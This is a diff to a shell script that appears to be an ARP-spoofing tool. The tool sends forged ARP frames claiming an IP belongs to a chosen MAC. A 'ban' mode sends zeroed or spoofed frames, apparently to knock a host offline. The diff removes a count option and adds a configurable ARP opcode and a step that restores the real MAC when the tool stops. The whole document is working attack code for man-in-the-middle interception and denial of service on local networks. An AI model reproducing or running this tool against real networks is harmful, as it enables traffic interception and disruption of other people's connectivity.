@@ -126,7 +126,7 @@ gw_mac_cached() {
 	printf '%s' "$hwaddr" | tr 'A-F' 'a-f'
 }
 
-gw_mac_resolve() {
+arp_mac_resolve() {
 	local ifname=$1 ip=$2 mac out
 
 	mac=$(gw_mac_cached "$ip" "$ifname") && [ -n "$mac" ] && {
@@ -167,7 +167,7 @@ fill_info() {
 	if [ -n "$gw" ]; then
 		info_gw=$gw
 		if [ "$resolve" = 1 ]; then
-			mac=$(gw_mac_resolve "$name" "$gw" 2>/dev/null || true)
+			mac=$(arp_mac_resolve "$name" "$gw" 2>/dev/null || true)
 		else
 			mac=$(gw_mac_cached "$gw" "$name" 2>/dev/null || true)
 		fi
@@ -409,8 +409,8 @@ cleanup_exit() {
 
 cmd_worker() {
 	local IFACE=$1 SRC_IP=$2 SRC_MAC=$3 DST_IP=$4 DST_MAC=$5
-	local MODE=$6 COUNT=$7 DURATION=$8 INTERVAL=$9 ZERO_SHA=${10}
-	local i=0 sha
+	local MODE=$6 DURATION=$7 INTERVAL=$8 ARPOP=$9 RESTORE=${10} ZERO_SHA=${11}
+	local i=0 sha restore_mac="" restore_src=""
 
 	STOP=0
 	SLEEP_PID=""
@@ -418,24 +418,29 @@ cmd_worker() {
 	trap '' HUP
 	trap cleanup_exit EXIT
 
+	if [ "$RESTORE" = 1 ]; then
+		restore_mac=$(arp_mac_resolve "$IFACE" "$SRC_IP" 2>/dev/null || true)
+		restore_src=$(iface_mac "$IFACE" 2>/dev/null || true)
+		[ -n "$restore_src" ] || restore_src=$SRC_MAC
+	fi
+
 	log "interface: $IFACE"
-	log "mode: $MODE"
+	log "mode: $MODE (arpop $ARPOP)"
 	log "claim: $SRC_IP is at $SRC_MAC"
 	log "target: $DST_IP / $DST_MAC"
-
-	if [ "$MODE" = "ban" ]; then
-		log "phase 1: eth/tha $ZERO_MAC, sha $([ "$ZERO_SHA" = 1 ] && echo "$ZERO_MAC" || echo "$SRC_MAC")"
-		if [ "$DURATION" -gt 0 ]; then
-			log "duration: ${DURATION}s, interval: ${INTERVAL}s"
+	if [ "$DURATION" -gt 0 ]; then
+		log "duration: ${DURATION}s, interval: ${INTERVAL}s"
+	else
+		log "duration: infinite, interval: ${INTERVAL}s"
+	fi
+	if [ "$RESTORE" = 1 ]; then
+		if [ -n "$restore_mac" ]; then
+			log "restore: $SRC_IP -> $restore_mac"
 		else
-			log "duration: infinite, interval: ${INTERVAL}s"
+			log "restore: real MAC of $SRC_IP not found, will skip"
 		fi
 	else
-		if [ "$COUNT" -gt 0 ]; then
-			log "count: $COUNT, interval: ${INTERVAL}s"
-		else
-			log "count: infinite, interval: ${INTERVAL}s"
-		fi
+		log "restore: disabled"
 	fi
 
 	if [ "$MODE" = "ban" ]; then
@@ -444,12 +449,13 @@ cmd_worker() {
 		else
 			sha=$SRC_MAC
 		fi
+		log "phase 1: eth/tha $ZERO_MAC, sha $sha"
 
 		while [ "$STOP" = 0 ]; do
 			i=$((i + 1))
-			if ! send_frame "$ZERO_MAC" "$SRC_MAC" "$sha" "$ZERO_MAC" "$DST_IP" 2; then
+			if ! send_frame "$ZERO_MAC" "$SRC_MAC" "$sha" "$ZERO_MAC" "$DST_IP" "$ARPOP"; then
 				log "failed, stopping"
-				exit 1
+				break
 			fi
 
 			if [ "$DURATION" -gt 0 ]; then
@@ -460,29 +466,31 @@ cmd_worker() {
 			fi
 			wait_interval
 		done
-
-		log "phase 2: final ARP request to $DST_MAC"
-		if ! send_frame "$DST_MAC" "$SRC_MAC" "$SRC_MAC" "$DST_MAC" "$DST_IP" 1; then
-			log "failed, stopping"
-			exit 1
-		fi
-		log "final frame sent"
 	else
 		while [ "$STOP" = 0 ]; do
 			i=$((i + 1))
-			if ! send_frame "$DST_MAC" "$SRC_MAC" "$SRC_MAC" "$DST_MAC" "$DST_IP" 1; then
+			if ! send_frame "$DST_MAC" "$SRC_MAC" "$SRC_MAC" "$DST_MAC" "$DST_IP" "$ARPOP"; then
 				log "failed, stopping"
-				exit 1
+				break
 			fi
 
-			if [ "$COUNT" -gt 0 ]; then
-				log "[$i/$COUNT] sent to $DST_IP / $DST_MAC"
-				[ "$i" -ge "$COUNT" ] && break
+			if [ "$DURATION" -gt 0 ]; then
+				log "[$i/$DURATION] sent to $DST_IP / $DST_MAC"
+				[ "$i" -ge "$DURATION" ] && break
 			else
 				log "[$i] sent to $DST_IP / $DST_MAC"
 			fi
 			wait_interval
 		done
+	fi
+
+	if [ "$RESTORE" = 1 ] && [ -n "$restore_mac" ]; then
+		log "restore: sending $SRC_IP -> $restore_mac"
+		if send_frame "$DST_MAC" "$restore_src" "$restore_mac" "$DST_MAC" "$DST_IP" "$ARPOP"; then
+			log "restore frame sent"
+		else
+			log "restore failed"
+		fi
 	fi
 
 	if [ "$STOP" = 1 ]; then
@@ -494,7 +502,7 @@ cmd_worker() {
 
 cmd_start() {
 	local ifname="" src_ip="" src_mac="" dst_ip="" dst_mac=""
-	local mode="spoof" count="0" duration="0" interval="1" zero_sha=0
+	local mode="spoof" duration="0" interval="1" arpop="1" restore=1 zero_sha=0
 	local pid
 
 	while [ $# -gt 0 ]; do
@@ -505,9 +513,11 @@ cmd_start() {
 			--dst-ip) dst_ip=$2; shift 2 ;;
 			--dst-mac) dst_mac=$2; shift 2 ;;
 			--mode) mode=$2; shift 2 ;;
-			--count) count=$2; shift 2 ;;
 			--duration) duration=$2; shift 2 ;;
 			--interval) interval=$2; shift 2 ;;
+			--arpop) arpop=$2; shift 2 ;;
+			--restore) restore=$2; shift 2 ;;
+			--no-restore) restore=0; shift ;;
 			--zero-sha) zero_sha=1; shift ;;
 			*) echo "unknown option: $1" >&2; return 1 ;;
 		esac
@@ -526,12 +536,19 @@ cmd_start() {
 	mac_valid "$dst_mac" || { echo "invalid --dst-mac" >&2; return 1; }
 	case "$mode" in spoof|ban) ;; *) echo "invalid --mode" >&2; return 1 ;; esac
 
-	nonneg_int "$count" || { echo "invalid --count" >&2; return 1; }
 	nonneg_int "$duration" || { echo "invalid --duration" >&2; return 1; }
 	nonneg_int "$interval" && [ "$interval" -ge 1 ] || {
 		echo "invalid --interval" >&2
 		return 1
 	}
+	nonneg_int "$arpop" && [ "$arpop" -ge 1 ] && [ "$arpop" -le 255 ] || {
+		echo "invalid --arpop" >&2
+		return 1
+	}
+	case "$restore" in
+		0|1) ;;
+		*) echo "invalid --restore" >&2; return 1 ;;
+	esac
 
 	if [ ! -x "$ARPSCAN" ]; then
 		echo "arp-scan not found at $ARPSCAN" >&2
@@ -545,7 +562,7 @@ cmd_start() {
 
 	: > "$LOG_FILE"
 	"$0" __worker "$ifname" "$src_ip" "$src_mac" "$dst_ip" "$dst_mac" \
-		"$mode" "$count" "$duration" "$interval" "$zero_sha" \
+		"$mode" "$duration" "$interval" "$arpop" "$restore" "$zero_sha" \
 		>>"$LOG_FILE" 2>&1 &
 	pid=$!
 	echo "$pid" > "$PID_FILE"
@@ -595,8 +612,8 @@ Usage:
   $0 scan <iface>
   $0 fingerprint <iface> <ip> [mac]
   $0 start --iface IF --src-ip IP --src-mac MAC --dst-ip IP --dst-mac MAC
-           [--mode spoof|ban] [--count N] [--duration SEC]
-           [--interval SEC] [--zero-sha]
+           [--mode spoof|ban] [--duration SEC] [--interval SEC]
+           [--arpop N] [--restore 0|1] [--zero-sha]
   $0 stop
   $0 poll
 EOF
